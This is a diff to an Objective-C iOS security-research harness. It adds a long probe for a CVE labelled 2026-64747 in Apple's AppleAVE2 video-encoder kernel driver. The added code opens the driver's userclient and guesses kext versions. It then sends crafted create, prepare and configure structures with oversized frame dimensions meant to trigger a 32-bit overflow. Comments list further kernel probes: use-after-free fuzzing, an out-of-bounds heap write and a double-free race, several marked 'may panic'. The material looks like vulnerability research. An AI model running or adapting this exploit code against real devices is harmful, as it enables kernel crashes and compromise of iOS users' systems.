@@ -31,6 +31,7 @@
 #import <CoreMedia/CoreMedia.h>
 #import <CoreVideo/CoreVideo.h>
 #import <CoreML/CoreML.h>
+#import <objc/runtime.h>
 
 static FILE *g_oursword_log = NULL;
 static UITextView *gLogView = nil;
@@ -4108,16 +4109,16 @@ static void ave_ntl_probe(void)
         }
         VTSessionSetProperty(session, kVTCompressionPropertyKey_RealTime,
                              kCFBooleanTrue);
-        VTSessionSetProperty(session, kVTCompressionPropertyKey_
-                             AllowFrameReordering, kCFBooleanTrue);
-        VTSessionSetProperty(session, kVTCompressionPropertyKey_
-                             AllowTemporalCompression, kCFBooleanTrue);
         VTSessionSetProperty(session,
-            CFSTR("ExpectedFrameRate"), @30);
+            kVTCompressionPropertyKey_AllowFrameReordering, kCFBooleanTrue);
         VTSessionSetProperty(session,
-            CFSTR("BaseLayerFrameRate"), @15);
+            kVTCompressionPropertyKey_AllowTemporalCompression, kCFBooleanTrue);
+        VTSessionSetProperty(session,
+            CFSTR("ExpectedFrameRate"), (__bridge CFTypeRef)@30);
+        VTSessionSetProperty(session,
+            CFSTR("BaseLayerFrameRate"), (__bridge CFTypeRef)@15);
         OSStatus ps = VTSessionSetProperty(session,
-            CFSTR("NumberOfTemporalLayers"), @(ntl));
+            CFSTR("NumberOfTemporalLayers"), (__bridge CFTypeRef)@(ntl));
         printf("[i] ave2ntl: NTL=%d set st=%d\n", ntl, (int)ps);
         sum_line("ave2ntl: NTL=%d set st=%d", ntl, (int)ps);
 
@@ -4136,8 +4137,7 @@ static void ave_ntl_probe(void)
         for (int i = 0; i < 40; i++) {
             CMTime pts = CMTimeMake(i, 30);
             OSStatus es = VTCompressionSessionEncodeFrame(
-                session, pb, pts, kCMTimeInvalid, kCMTimeInvalid,
-                NULL, NULL);
+                session, pb, pts, kCMTimeInvalid, NULL, NULL, NULL);
             if (es != noErr) {
                 printf("[i] ave2ntl: encode[%d] st=%d\n", i, (int)es);
                 break;
@@ -4149,6 +4149,352 @@ static void ave_ntl_probe(void)
         printf("[i] ave2ntl: NTL=%d cycle done (kernel alive)\n", ntl);
     }
     sum_line("ave2ntl: all NTL cycles done - kernel alive");
+}
+
+// ===== CVE-2026-64747 AppleAVE2 wire-format probe (macOS PoC -> iOS 18.7.8) =====
+// macOS 26.6 / AppleAVE2 905.x wire format is RE'd in CVE-2026-64747 repo:
+//   sel1 create  = 0x920-byte struct, version @+0x28, encType @+0x918
+//   sel4 config  = 0x1a0a0-byte struct, w/h @+0xd90/+0xd94, mode-5 knobs
+//                  @+0x2f64/+0x2f68/+0x2f74, views/layers @+0x3130/+0x312c
+// iOS 18.7.x ABI is different (hidgate CandProbe / 18.7.2 kext RE):
+//   AppleAVE2Driver sel1 Open    = 0x6e0-byte struct, version @+0x28,
+//                                  VideoParams w/h @+0x698/+0x69c
+//   sel4 Prepare = 0x2df70-byte struct, sel5 Start = 0x2df70 -> 0x2d0
+// The iOS kext version is NOT the macOS 905.x string; try registry
+// CFBundleVersion first, then plausible 803.7x values.
+#define AVE2IOS_OPEN_IN    0x6e0u
+#define AVE2IOS_OPEN_OUT   0x28u
+#define AVE2IOS_PREP_IN    0x2df70u
+#define AVE2IOS_PREP_OUT   0x20u
+#define AVE2IOS_START_IN   0x2df70u
+#define AVE2IOS_START_OUT  0x2d0u
+#define AVE2IOS_OFF_W      0x698u
+#define AVE2IOS_OFF_H      0x69cu
+
+static kern_return_t ave2_64747_cfg4(io_connect_t conn, const void *in, size_t insz,
+                                     int use_async, unsigned char *out, size_t *outsz,
+                                     const char *tag)
+{
+    if (!use_async) {
+        kern_return_t kr = IOConnectCallStructMethod(conn, AVE2_SEL_CONFIGURE,
+                                                     in, insz, out, outsz);
+        uint32_t st = (*outsz >= 0x1c) ? *(uint32_t *)(out + 0x18) : 0xdeadbeefu;
+        printf("[i] ave64747: %s sync kr=0x%x outsz=0x%zx st=0x%x\n",
+               tag, kr, *outsz, st);
+        return kr;
+    }
+    mach_port_t wake = MACH_PORT_NULL;
+    kern_return_t mkr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wake);
+    if (mkr != KERN_SUCCESS) {
+        printf("[i] ave64747: %s async wake alloc kr=0x%x\n", tag, mkr);
+        return mkr;
+    }
+    uint64_t aref[8];
+    memset(aref, 0, sizeof(aref));
+    aref[0] = (uint64_t)wake;
+    kern_return_t kr = IOConnectCallAsyncStructMethod(conn, AVE2_SEL_CONFIGURE, wake,
+                                                      aref, 1, in, insz, out, outsz);
+    usleep(80000); // let the async trap land before the next variant
+    mach_port_deallocate(mach_task_self(), wake);
+    printf("[i] ave64747: %s async kr=0x%x outsz=0x%zx (st unreliable async)\n",
+           tag, kr, *outsz);
+    return kr;
+}
+
+static void ave2_64747_probe(void)
+{
+    printf("[i] ave64747: CVE-2026-64747 wire probe start\n");
+    sum_line("ave64747: wire probe start");
+
+    // ---- service discovery: exact names first, then class-name scan ----
+    static const char *names[] = {
+        "AppleAVE2Driver", "AppleAVE2", "AppleAVE2UserClient", "AVEDriver",
+    };
+    io_service_t svc = 0;
+    io_connect_t conn = 0;
+    const char *svc_name = NULL;
+    char svc_name_buf[128]; memset(svc_name_buf, 0, sizeof(svc_name_buf));
+    kern_return_t open_kr = KERN_FAILURE;
+    for (unsigned n = 0; n < sizeof(names)/sizeof(names[0]) && !conn; n++) {
+        io_service_t cand = iosvc_find(names[n]);
+        if (!cand) {
+            printf("[i] ave64747: service %s not found\n", names[n]);
+            continue;
+        }
+        open_kr = IOServiceOpen(cand, mach_task_self(), 1, &conn);
+        printf("[i] ave64747: open %s type=1 kr=0x%x conn=%u\n",
+               names[n], open_kr, conn);
+        if (open_kr == KERN_SUCCESS && conn) {
+            svc = cand; svc_name = names[n];
+        } else {
+            IOObjectRelease(cand);
+            conn = 0;
+        }
+    }
+    if (!conn) {
+        io_iterator_t it = 0;
+        if (IOServiceGetMatchingServices(kIOMainPortDefault,
+                IOServiceMatching("IOService"), &it) == KERN_SUCCESS && it) {
+            io_service_t e;
+            while ((e = IOIteratorNext(it)) != 0) {
+                if (svc) { IOObjectRelease(e); continue; } // drain iterator cleanly
+                io_name_t cname; memset(cname, 0, sizeof(cname));
+                BOOL match = NO;
+                if (IOObjectGetClass(e, cname) == KERN_SUCCESS) {
+                    NSString *cls = [NSString stringWithUTF8String:cname];
+                    match = ([cls rangeOfString:@"AVE" options:NSCaseInsensitiveSearch].location != NSNotFound ||
+                             [cls rangeOfString:@"AVD" options:NSCaseInsensitiveSearch].location != NSNotFound);
+                }
+                if (!match) { IOObjectRelease(e); continue; }
+                open_kr = IOServiceOpen(e, mach_task_self(), 1, &conn);
+                printf("[i] ave64747: class-scan %s type=1 kr=0x%x conn=%u\n",
+                       cname, open_kr, conn);
+                if (open_kr == KERN_SUCCESS && conn) {
+                    svc = e;
+                    snprintf(svc_name_buf, sizeof(svc_name_buf), "%s", cname);
+                    svc_name = svc_name_buf;
+                } else {
+                    IOObjectRelease(e);
+                    conn = 0;
+                }
+            }
+            IOObjectRelease(it);
+        }
+    }
+    if (!conn || !svc) {
+        printf("[i] ave64747: no usable AppleAVE2 userclient (last open kr=0x%x)\n", open_kr);
+        sum_line("ave64747: open failed kr=0x%x", open_kr);
+        return;
+    }
+    printf("[i] ave64747: opened via %s conn=%u\n", svc_name ? svc_name : "?", conn);
+    sum_line("ave64747: open ok via %s conn=%u", svc_name ? svc_name : "?", conn);
+
+    // ---- version discovery: registry property, then plausible kext versions ----
+    char regver[64]; memset(regver, 0, sizeof(regver));
+    static const CFStringRef pkeys[] = {
+        CFSTR("CFBundleVersion"), CFSTR("BundleVersion"), CFSTR("Version"),
+        CFSTR("IOKitVersion"), CFSTR("AppleAVE2Version"),
+    };
+    for (unsigned i = 0; i < sizeof(pkeys)/sizeof(pkeys[0]) && !regver[0]; i++) {
+        CFTypeRef v = IORegistryEntryCreateCFProperty(svc, pkeys[i],
+                                                    kCFAllocatorDefault, 0);
+        if (!v) continue;
+        if (CFGetTypeID(v) == CFStringGetTypeID()) {
+            CFStringGetCString((CFStringRef)v, regver, sizeof(regver),
+                               kCFStringEncodingUTF8);
+        } else if (CFGetTypeID(v) == CFNumberGetTypeID()) {
+            double d = 0;
+            if (CFNumberGetValue((CFNumberRef)v, kCFNumberDoubleType, &d))
+                snprintf(regver, sizeof(regver), "%.0f", d);
+        }
+        CFRelease(v);
+    }
+    if (regver[0])
+        printf("[i] ave64747: registry version=%s\n", regver);
+    else
+        printf("[i] ave64747: registry version not found; using guesses\n");
+
+    const char *candv[10]; int ncv = 0;
+    if (regver[0]) candv[ncv++] = regver;
+    static const char *gv[] = {
+        "803.73.1", "803.73.2", "803.73.3", "803.71.1", "803.63.3",
+        "905.40.1", "1.0",
+    };
+    for (unsigned i = 0; i < sizeof(gv)/sizeof(gv[0]) && ncv < 10; i++) {
+        int dup = 0;
+        for (int j = 0; j < ncv; j++)
+            if (!strcmp(candv[j], gv[i])) { dup = 1; break; }
+        if (!dup) candv[ncv++] = gv[i];
+    }
+    printf("[i] ave64747: version candidates (%d):", ncv);
+    for (int i = 0; i < ncv; i++) printf(" %s", candv[i]);
+    printf("\n");
+
+    static const struct { int32_t w, h; const char *tag; } dims[] = {
+        { 64656, 8080, "lrb5-64656x8080" },
+        { 65424, 8080, "lrb5-65424x8080" },
+        { 65424, 5264, "lrb5-alt-65424x5264" },
+        { 46341, 46341, "ios-over-int32max" },
+        { 8192,  8192,  "control-8192" },
+    };
+    static const struct { int32_t w, h; const char *tag; } ios_dims[] = {
+        { 64656, 8080, "ios-open-64656x8080" },
+        { 46341, 46341, "ios-open-46341x46341" },
+        { 1920,  1080,  "ios-open-1080p" },
+    };
+
+    // ---- iOS 18.7.x ABI first: sel1 Open (0x6e0) carries dims @+0x698/+0x69c ----
+    int ios_open_ok = 0;
+    uint64_t ios_cookie = 0;
+    {
+        uint8_t *oin = calloc(1, AVE2IOS_OPEN_IN);
+        if (!oin) { printf("[i] ave64747: calloc ios-open failed\n"); goto ave64747_done; }
+        uint8_t oout[AVE2IOS_OPEN_OUT];
+        for (int vi = 0; vi < ncv && !ios_open_ok; vi++) {
+            for (unsigned di = 0; di < sizeof(ios_dims)/sizeof(ios_dims[0]) && !ios_open_ok; di++) {
+                memset(oin, 0, AVE2IOS_OPEN_IN);
+                memset(oout, 0, sizeof(oout));
+                size_t vl = strlen(candv[vi]); if (vl > 14) vl = 14;
+                memcpy(oin + AVE2_OFF_VERSION, candv[vi], vl);
+                // NB: iOS open is only 0x6e0 bytes - the macOS log-index field
+                // at +0x808 does NOT exist here. Keep the rest zeroed.
+                wr32(oin, AVE2IOS_OFF_W, (uint32_t)ios_dims[di].w);
+                wr32(oin, AVE2IOS_OFF_H, (uint32_t)ios_dims[di].h);
+                // +0x38 flag / +0xa8 substruct are UNKNOWN; leave zeroed.
+                size_t osz = sizeof(oout);
+                kern_return_t kr = IOConnectCallStructMethod(conn, AVE2_SEL_CREATE,
+                                                             oin, AVE2IOS_OPEN_IN,
+                                                             oout, &osz);
+                uint32_t st = (osz >= 0x1c) ? *(uint32_t *)(oout + 0x18) : 0xdeadbeefu;
+                if (osz >= 8) ios_cookie = *(uint64_t *)oout;
+                printf("[i] ave64747: ios-open v=%s %s -> kr=0x%x osz=0x%zx st=0x%x cookie=0x%llx\n",
+                       candv[vi], ios_dims[di].tag, kr, osz, st,
+                       (unsigned long long)ios_cookie);
+                if (kr == KERN_SUCCESS) ios_open_ok = 1;
+            }
+        }
+        free(oin);
+    }
+    if (ios_open_ok) {
+        printf("[i] ave64747: iOS open accepted cookie=0x%llx -> prepare/start\n",
+               (unsigned long long)ios_cookie);
+        sum_line("ave64747: ios open ok cookie=0x%llx", (unsigned long long)ios_cookie);
+
+        // sel4 Prepare = 0x2df70. Width/height offset is not fully RE'd on iOS;
+        // try the open-param offset (+0x698/+0x69c) and the macOS absolute
+        // offset (+0xd90/+0xd94) as the two plausible VideoParams homes.
+        uint8_t *prep = calloc(1, AVE2IOS_PREP_IN);
+        if (!prep) { printf("[i] ave64747: calloc ios-prep failed\n"); goto ave64747_done; }
+        uint8_t pout[AVE2IOS_PREP_OUT];
+        static const struct { uint32_t wo, ho; const char *tag; } poffs[] = {
+            { AVE2IOS_OFF_W, AVE2IOS_OFF_H, "ios-off-698" },
+            { AVE2_OFF_WIDTH, AVE2_OFF_HEIGHT, "mac-off-d90" },
+        };
+        int prep_ok = 0;
+        for (int sync = 0; sync < 2 && !prep_ok; sync++) {
+            for (unsigned di = 0; di < sizeof(dims)/sizeof(dims[0]) && !prep_ok; di++) {
+                for (unsigned pi = 0; pi < sizeof(poffs)/sizeof(poffs[0]) && !prep_ok; pi++) {
+                    // keep async attempts to the iOS-likely offset to bound calls
+                    if (sync && pi != 0) continue;
+                    memset(prep, 0, AVE2IOS_PREP_IN);
+                    memset(pout, 0, sizeof(pout));
+                    wr32(prep, poffs[pi].wo, (uint32_t)dims[di].w);
+                    wr32(prep, poffs[pi].ho, (uint32_t)dims[di].h);
+                    size_t osz = sizeof(pout);
+                    char tag[96];
+                    snprintf(tag, sizeof(tag), "ios-prep-%s %s %s",
+                             sync ? "async" : "sync", dims[di].tag, poffs[pi].tag);
+                    kern_return_t kr = ave2_64747_cfg4(conn, prep, AVE2IOS_PREP_IN,
+                                                       sync, pout, &osz, tag);
+                    if (kr == KERN_SUCCESS) prep_ok = 1;
+                }
+            }
+        }
+        if (prep_ok) {
+            // sel5 Start shares the prepare input size but has a 0x2d0 output.
+            memset(prep, 0, AVE2IOS_START_IN);
+            wr32(prep, AVE2IOS_OFF_W, 64656);
+            wr32(prep, AVE2IOS_OFF_H, 8080);
+            uint8_t sout[AVE2IOS_START_OUT]; memset(sout, 0, sizeof(sout));
+            size_t osz = sizeof(sout);
+            kern_return_t kr = IOConnectCallStructMethod(conn, AVE2_SEL_CONFIGURE + 1,
+                                                         prep, AVE2IOS_START_IN,
+                                                         sout, &osz);
+            printf("[i] ave64747: ios-start sel5 kr=0x%x osz=0x%zx\n", kr, osz);
+        } else {
+            printf("[i] ave64747: ios prepare did not return KERN_SUCCESS\n");
+        }
+        free(prep);
+    } else {
+        // ---- macOS 905.x ABI fallback: sel1 create 0x920 -> sel4 configure 0x1a0a0 ----
+        uint8_t *cin = calloc(1, AVE2_CREATE_IN);
+        if (!cin) { printf("[i] ave64747: calloc mac-create failed\n"); goto ave64747_done; }
+        uint8_t cout[AVE2_CREATE_OUT];
+        int mac_ok = 0;
+        uint64_t cookie = 0, cid = 0;
+        uint32_t cstatus = 0xffffffff;
+        uint64_t logidx = 0x100000;
+        for (int vi = 0; vi < ncv && !mac_ok; vi++) {
+            for (uint32_t enc = 1; enc <= 3 && !mac_ok; enc++) {
+                for (int var = 0; var < 2 && !mac_ok; var++) {
+                    memset(cin, 0, AVE2_CREATE_IN);
+                    memset(cout, 0, sizeof(cout));
+                    cookie = 0; cid = 0; cstatus = 0xffffffff;
+                    size_t vl = strlen(candv[vi]); if (vl > 14) vl = 14;
+                    memcpy(cin + AVE2_OFF_VERSION, candv[vi], vl);
+                    wr64(cin, AVE2_OFF_LOGIDX, logidx++);
+                    wr32(cin, AVE2_OFF_LOGLEVEL, 1);
+                    wr32(cin, AVE2_OFF_LOGCOUNT, 1);
+                    wr32(cin, AVE2_OFF_ENCTYPE, enc);
+                    if (var) wr32(cin, 0x38, 1); // PoC variant: create-params flag
+                    size_t cosz = sizeof(cout);
+                    kern_return_t ckr = IOConnectCallStructMethod(conn, AVE2_SEL_CREATE,
+                                                                   cin, AVE2_CREATE_IN,
+                                                                   cout, &cosz);
+                    if (cosz >= 0x20) {
+                        memcpy(&cookie, cout, 8);
+                        memcpy(&cstatus, cout + 0x18, 4);
+                        if (cosz >= 0x28) memcpy(&cid, cout + 0x20, 8);
+                    }
+                    printf("[i] ave64747: mac-create v=%s enc=%u var=%d -> kr=0x%x osz=0x%zx st=0x%x cookie=0x%llx id=0x%llx\n",
+                           candv[vi], enc, var, ckr, cosz, cstatus,
+                           (unsigned long long)cookie, (unsigned long long)cid);
+                    if (ckr == KERN_SUCCESS && cstatus == 0) mac_ok = 1;
+                }
+            }
+        }
+        free(cin);
+        if (!mac_ok) {
+            printf("[i] ave64747: no session create succeeded; skipping configure\n");
+            sum_line("ave64747: create failed - no configure");
+        } else {
+            printf("[i] ave64747: mac create ok cookie=0x%llx -> configure sel4\n",
+                   (unsigned long long)cookie);
+            sum_line("ave64747: mac create ok cookie=0x%llx", (unsigned long long)cookie);
+            uint8_t *cfg = calloc(1, AVE2_CFG_IN);
+            if (!cfg) { printf("[i] ave64747: calloc mac-cfg failed\n"); goto ave64747_done; }
+            uint8_t o4[AVE2_CFG_OUT];
+            for (unsigned di = 0; di < sizeof(dims)/sizeof(dims[0]); di++) {
+                for (int sync = 0; sync < 2; sync++) {
+                    memset(cfg, 0, AVE2_CFG_IN);
+                    memset(o4, 0, sizeof(o4));
+                    wr64(cfg, AVE2_OFF_DATACNT, 0);
+                    wr64(cfg, 0x18, 0);
+                    wr64(cfg, 0x20, 0);
+                    wr32(cfg, AVE2_OFF_PRIORITY, 0);
+                    wr32(cfg, AVE2_OFF_WIDTH, (uint32_t)dims[di].w);
+                    wr32(cfg, AVE2_OFF_HEIGHT, (uint32_t)dims[di].h);
+                    wr32(cfg, AVE2_OFF_SLICES, 1);
+                    wr32(cfg, AVE2_OFF_ENC_ECHO, 1);
+                    // HEVC 10-bit multipass / mode-5 knobs from ave2_wire.h
+                    wr32(cfg, AVE2_OFF_P6, 2);      // chroma 4:2:0
+                    wr32(cfg, AVE2_OFF_P8, 10);     // 10-bit
+                    cfg[AVE2_OFF_P9FLAG] = 0;       // bit0 = 0
+                    wr32(cfg, AVE2_OFF_NUMLAYERS, 1);
+                    wr32(cfg, AVE2_OFF_NUMVIEWS, 1);
+                    wr32(cfg, AVE2_OFF_SUBLAYERS, 0);
+                    wr32(cfg, AVE2_OFF_CHROMAFMT, 0); // valid value UNKNOWN on iOS
+                    size_t o4sz = sizeof(o4);
+                    char tag[96];
+                    snprintf(tag, sizeof(tag), "mac-cfg-%s %s",
+                             sync ? "async" : "sync", dims[di].tag);
+                    ave2_64747_cfg4(conn, cfg, AVE2_CFG_IN, sync, o4, &o4sz, tag);
+                }
+            }
+            // Defensive retry: completely zeroed configure struct once.
+            memset(cfg, 0, AVE2_CFG_IN);
+            memset(o4, 0, sizeof(o4));
+            size_t o4sz = sizeof(o4);
+            ave2_64747_cfg4(conn, cfg, AVE2_CFG_IN, 1, o4, &o4sz, "mac-cfg-async-zeroed");
+            free(cfg);
+        }
+    }
+
+ave64747_done:
+    IOServiceClose(conn);
+    IOObjectRelease(svc);
+    sum_line("ave64747: done - kernel alive");
+    printf("[i] ave64747: done\n");
 }
 
 @interface RootVC : UIViewController
@@ -4288,6 +4634,7 @@ static void ave_ntl_probe(void)
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
+        SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
